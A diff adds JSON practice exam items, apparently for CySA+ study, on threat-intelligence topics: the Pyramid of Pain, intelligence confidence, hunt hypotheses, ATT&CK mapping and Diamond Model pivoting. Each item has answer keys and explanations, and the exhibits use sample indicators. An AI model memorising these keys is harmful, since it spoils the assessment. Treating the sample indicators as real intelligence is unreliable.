+      "exhibitText": "Extracted indicators:\nA) MD5 hash of dropper: d41d8cd98f00b204e9800998ecf8427e\nB) C2 IP address: 45.61.139.8\nC) C2 domain: cdn-update.win\nD) TTP: spearphish -> macro -> LSASS dump -> SMB lateral movement\nPyramid of Pain: hash < IP < domain < network/host artifacts < tools < TTPs",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which indicator is EASIEST for the adversary to change (least pain)?",
+          "options": [
+            "The TTPs",
+            "The file hash (A)",
+            "The C2 domain (C)",
+            "The tools"
+          ],
+          "correctIndex": 1,
+          "explanation": "A file hash sits at the bottom of the pyramid; a single byte change yields a new hash, so blocking on hash causes the adversary almost no pain.",
+          "studyHint": "Bottom of the pyramid."
+        },
+        {
+          "id": "f2",
+          "label": "Which indicator causes the MOST pain to deny (top of pyramid)?",
+          "options": [
+            "The MD5 hash",
+            "The IP address",
+            "The TTPs (D)",
+            "The domain"
+          ],
+          "correctIndex": 2,
+          "explanation": "TTPs (the adversary's behaviors and tradecraft) are at the apex; forcing them to change how they operate is far costlier than swapping a hash, IP, or domain.",
+          "studyHint": "Behaviors, not atomic IOCs."
+        },
+        {
+          "id": "f3",
+          "label": "Compared to an IP, why does denying a domain cause slightly more pain?",
+          "options": [
+            "Domains cannot be blocked",
+            "Registering/standing up new domains takes more effort than rotating an IP, so it costs the adversary a bit more",
+            "IPs are higher on the pyramid than domains",
+            "Domains and IPs are identical in cost"
+          ],
+          "correctIndex": 1,
+          "explanation": "On the Pyramid of Pain, domain names sit above IP addresses: acquiring and operationalizing new domains is more effort than simply changing an IP, so denial costs the adversary more.",
+          "studyHint": "Effort to replace."
+        },
+        {
+          "id": "f4",
+          "label": "Why should detections emphasize higher-pyramid indicators?",
+          "options": [
+            "They are easier to collect",
+            "Detecting on tools and TTPs is more durable because adversaries cannot trivially change them, unlike hashes/IPs",
+            "Lower indicators never change",
+            "Higher indicators are always false positives"
+          ],
+          "correctIndex": 1,
+          "explanation": "Atomic IOCs (hashes, IPs) churn quickly, but tool and TTP-based detections endure across campaigns, giving longer-lasting defensive value despite being harder to build.",
+          "studyHint": "Durability of detection."
+        }
+      ],
+      "summary": "On the Pyramid of Pain, hashes (least pain) sit below IPs, then domains, then artifacts/tools, with TTPs at the top (most pain). Prioritize tool/TTP-based detections because they are far more durable than atomic IOCs.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-026",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-027",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 5,
+      "title": "Judging Threat Intelligence Confidence",
+      "brief": "Three intelligence inputs arrive about a possible campaign targeting your sector. Apply source reliability and corroboration to assign a confidence level before acting.",
+      "exhibitTitle": "intel://feed triage",
+      "exhibitText": "Item 1: ISAC bulletin + your own SIEM confirm same C2 IP hitting 3 of your hosts\nItem 2: A single anonymous pastebin post lists 'IOCs' with no context or date\nItem 3: Vendor report names a TTP also seen in your EDR telemetry this week\nAdmiralty-style grading: source reliability x information credibility\nGoal: weight action by confidence, avoid acting on unvetted data",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which item warrants the HIGHEST confidence?",
+          "options": [
+            "Item 2 (anonymous pastebin)",
+            "Item 1 (trusted ISAC bulletin corroborated by your own SIEM)",
+            "All equal",
+            "None can be trusted"
+          ],
+          "correctIndex": 1,
+          "explanation": "Item 1 combines a reliable, vetted source (ISAC) with first-party corroboration in your own telemetry, the strongest basis for high confidence and action.",
+          "studyHint": "Reliable source plus internal corroboration."
+        },
+        {
+          "id": "f2",
+          "label": "Why is Item 2 (anonymous pastebin) low confidence?",
+          "options": [
+            "It is encrypted",
+            "Unknown/untrusted source, no context, no date, and no corroboration, so reliability and credibility are both low",
+            "It came from a vendor",
+            "It matches your EDR"
+          ],
+          "correctIndex": 1,
+          "explanation": "An anonymous, contextless, undated post from an unvetted source with no corroboration scores low on both source reliability and information credibility, so it should not drive action alone.",
+          "studyHint": "Source reliability and corroboration."
+        },
+        {
+          "id": "f3",
+          "label": "What most increases confidence in an intel item?",
+          "options": [
+            "A flashier report layout",
+            "Corroboration from multiple independent, reliable sources and your own telemetry",
+            "Being the newest item",
+            "A higher price tag"
+          ],
+          "correctIndex": 1,
+          "explanation": "Confidence rises when independent, reliable sources agree and the claim is corroborated by your own internal observations, reducing the chance of error or deception.",
+          "studyHint": "Independent agreement."
+        },
+        {
+          "id": "f4",
+          "label": "How should low-confidence intel (Item 2) be handled?",
+          "options": [
+            "Immediately block everything it lists in production",
+            "Track/monitor it and seek corroboration before taking disruptive action",
+            "Delete it without recording",
+            "Treat it as fully confirmed"
+          ],
+          "correctIndex": 1,
+          "explanation": "Low-confidence indicators are recorded and watched for corroboration rather than driving disruptive blocking, balancing diligence against false positives and potential misdirection.",
+          "studyHint": "Don't ignore, but don't over-react."
+        }
+      ],
+      "summary": "Confidence = source reliability x corroboration. The ISAC item confirmed in your SIEM is high confidence and actionable; the anonymous pastebin is low confidence and should be monitored for corroboration, not blindly enforced.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-027",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-028",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 5,
+      "title": "Forming a Threat Hunt Hypothesis",
+      "brief": "Recent intel reports that an actor targeting your industry uses scheduled tasks for persistence and WMI for execution. Translate this into a testable, intel-driven hunt hypothesis.",
+      "exhibitTitle": "hunt://hypothesis builder",
+      "exhibitText": "Intel: actor 'TEMP-Marlin' uses schtasks persistence + WMI lateral exec\nAvailable data: Sysmon (1,3,11,13), Windows Security, EDR process tree\nCrown jewels: finance file servers, AD tier-0\nHypothesis-driven (not just alert-driven) hunting\nGoal: a specific, falsifiable hypothesis tied to data you can query",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which is the strongest hunt hypothesis?",
+          "options": [
+            "The network might be hacked",
+            "If TEMP-Marlin is present, we will find anomalous schtasks creation (Sysmon/4698) and WMI process spawns (Sysmon 1) on or pivoting toward tier-0/finance hosts",
+            "Someone clicked a phishing email last year",
+            "Malware exists somewhere"
+          ],
+          "correctIndex": 1,
+          "explanation": "A good hypothesis is specific and testable: it names the expected behavior (schtasks + WMI exec), the data to query (Sysmon/event IDs), and the scope (tier-0/finance), so it can be confirmed or refuted.",
+          "studyHint": "Specific behavior + data source + scope."
+        },
+        {
+          "id": "f2",
+          "label": "What kind of hunting does this represent?",
+          "options": [
+            "Signature-only detection",
+            "Hypothesis-driven (intelligence-led) hunting",
+            "Penetration testing",
+            "Vulnerability scanning"
+          ],
+          "correctIndex": 1,
+          "explanation": "Starting from threat intel about an actor's TTPs and proactively searching telemetry for those behaviors is hypothesis-driven, intelligence-led threat hunting.",
+          "studyHint": "Driven by intel, not an alert."
+        },
+        {
+          "id": "f3",
+          "label": "Which data sources best test this hypothesis?",
+          "options": [
+            "Only firewall deny logs",
+            "Sysmon process-creation (ID 1) and scheduled-task (ID 4698) events plus EDR process trees",
+            "Only DHCP leases",
+            "Only printer logs"
+          ],
+          "correctIndex": 1,
+          "explanation": "WMI execution surfaces as process-creation (Sysmon 1) and task persistence as task-creation events (4698); paired with EDR process trees these directly test the hypothesized TTPs.",
+          "studyHint": "Process creation and task creation events."
+        },
+        {
+          "id": "f4",
+          "label": "If the hunt finds no evidence, what is the correct conclusion?",
+          "options": [
+            "The hypothesis was useless",
+            "The hypothesis is not supported in the searched data; document findings, refine, and improve detections",
+            "Declare the actor definitely absent everywhere forever",
+            "Repeat the same query indefinitely"
+          ],
+          "correctIndex": 1,
+          "explanation": "A null result refutes the hypothesis within scope; you document it, refine the hypothesis or data coverage, and convert insights into detections, hunting is iterative, not pass/fail.",
+          "studyHint": "Falsifiability of a hypothesis."
+        }
+      ],
+      "summary": "Intel-led hunting turns actor TTPs into a specific, falsifiable hypothesis: search Sysmon 1/4698 and EDR trees for schtasks persistence and WMI execution toward tier-0/finance assets. A null result refines the hypothesis and feeds new detections.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-028",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-029",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 5,
+      "title": "Mapping a Phishing Intrusion to ATT&CK Techniques",
+      "brief": "A finished-intel report describes a phishing-led intrusion. Map the key steps to specific MITRE ATT&CK techniques (not just tactics) to drive detections.",
+      "exhibitTitle": "intel://report APT-style intrusion summary",
+      "exhibitText": "Step A: victim receives email with malicious .docm attachment and opens it\nStep B: macro launches powershell -enc to download a payload\nStep C: payload schedules a task to run at logon for persistence\nStep D: actor dumps LSASS to harvest credentials\nMap each step to an ATT&CK technique",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Step A (malicious attachment opened) maps to which technique?",
+          "options": [
+            "Phishing: Spearphishing Attachment (T1566.001)",
+            "Valid Accounts (T1078)",
+            "Data Encrypted for Impact (T1486)",
+            "Network Sniffing (T1040)"
+          ],
+          "correctIndex": 0,
+          "explanation": "A weaponized email attachment that the user opens is Phishing: Spearphishing Attachment (T1566.001), an Initial Access technique.",
+          "studyHint": "Delivery via attachment."
+        },
+        {
+          "id": "f2",
+          "label": "Step B (macro -> powershell -enc) maps to which technique?",
+          "options": [
+            "Command and Scripting Interpreter: PowerShell (T1059.001)",
+            "Brute Force (T1110)",
+            "Exfiltration Over C2 (T1041)",
+            "Service Stop (T1489)"
+          ],
+          "correctIndex": 0,
+          "explanation": "Encoded PowerShell launched by a macro is Command and Scripting Interpreter: PowerShell (T1059.001), an Execution technique.",
+          "studyHint": "Scripting interpreter execution."
+        },
+        {
+          "id": "f3",
+          "label": "Step C (logon scheduled task) maps to which technique?",
+          "options": [
+            "Scheduled Task/Job: Scheduled Task (T1053.005)",
+            "Process Injection (T1055)",
+            "Account Discovery (T1087)",
+            "Rogue DHCP"
+          ],
+          "correctIndex": 0,
+          "explanation": "Creating a scheduled task to run at logon for persistence is Scheduled Task/Job: Scheduled Task (T1053.005).",
+          "studyHint": "Autostart persistence via a task."
+        },
+        {
+          "id": "f4",
+          "label": "Step D (LSASS dump) maps to which technique?",
+          "options": [
+            "OS Credential Dumping: LSASS Memory (T1003.001)",
+            "Phishing (T1566)",
+            "Data Staged (T1074)",
+            "System Shutdown/Reboot (T1529)"
+          ],
+          "correctIndex": 0,
+          "explanation": "Dumping LSASS memory to extract credentials is OS Credential Dumping: LSASS Memory (T1003.001), a Credential Access technique.",
+          "studyHint": "Credential harvesting from memory."
+        }
+      ],
+      "summary": "The intrusion maps to T1566.001 (spearphishing attachment), T1059.001 (PowerShell), T1053.005 (scheduled task persistence), and T1003.001 (LSASS dumping), each pointing to concrete detections across the kill chain.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-029",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-030",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 5,
+      "title": "Diamond Model and Indicator Pivoting",
+      "brief": "An analyst is enriching an intrusion using the Diamond Model and wants to pivot from one known vertex to discover related infrastructure and victims. Apply the model correctly.",
+      "exhibitTitle": "intel://diamond enrichment",
+      "exhibitText": "Diamond Model vertices: Adversary - Capability - Infrastructure - Victim\nKnown: Infrastructure = C2 domain cdn-update.win (resolves to 45.61.139.8)\nCapability: a packed loader 'upd.exe' (imphash known)\nVictim: three finance-sector hosts so far\nGoal: pivot from infrastructure to find other victims and adversary links",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "The four core vertices of the Diamond Model are:",
+          "options": [
+            "Adversary, Capability, Infrastructure, Victim",
+            "People, Process, Technology, Data",
+            "Detect, Deny, Disrupt, Degrade",
+            "Confidentiality, Integrity, Availability, Safety"
+          ],
+          "correctIndex": 0,
+          "explanation": "The Diamond Model of Intrusion Analysis links four core vertices: Adversary, Capability, Infrastructure, and Victim, connected by relationships in each event.",
+          "studyHint": "Recall the model."
+        },
+        {
+          "id": "f2",
+          "label": "Pivoting from the C2 IP (45.61.139.8) to find other domains hosted there is an example of pivoting along which vertex?",
+          "options": [
+            "Infrastructure",
+            "Victim",
+            "Capability",
+            "Adversary"
+          ],
+          "correctIndex": 0,
+          "explanation": "Resolving an IP to other domains/hosts it serves is pivoting on the Infrastructure vertex to uncover related adversary infrastructure.",
+          "studyHint": "It is shared hosting infrastructure."
+        },
+        {
+          "id": "f3",
+          "label": "Using the loader's imphash to find other samples and affected hosts pivots on which vertex?",
+          "options": [
+            "Capability",
+            "Infrastructure",
+            "Victim",
+            "Adversary"
+          ],
+          "correctIndex": 0,
+          "explanation": "An imphash characterizes the malware (the Capability vertex); searching for it across telemetry/repositories reveals other samples and victims using the same tooling.",
+          "studyHint": "The malware itself."
+        },
+        {
+          "id": "f4",
+          "label": "Why is Diamond Model pivoting valuable to a hunt?",
+          "options": [
+            "It encrypts indicators",
+            "Relationships between vertices let analysts expand from a single known element to discover related infrastructure, capabilities, and additional victims",
+            "It replaces the need for logs",
+            "It only documents one event"
+          ],
+          "correctIndex": 1,
+          "explanation": "Because the vertices are linked, knowing one (e.g., infrastructure) lets analysts pivot to discover associated capabilities, other victims, and ultimately adversary attribution, broadening the investigation.",
+          "studyHint": "Expanding from one IOC to the whole picture."
+        }
+      ],
+      "summary": "The Diamond Model links Adversary, Capability, Infrastructure, and Victim. Pivoting on Infrastructure (IP-to-domains) and Capability (imphash) expands a single IOC into related infrastructure, samples, and additional victims for the hunt.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-030",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    }
+  ]
+}
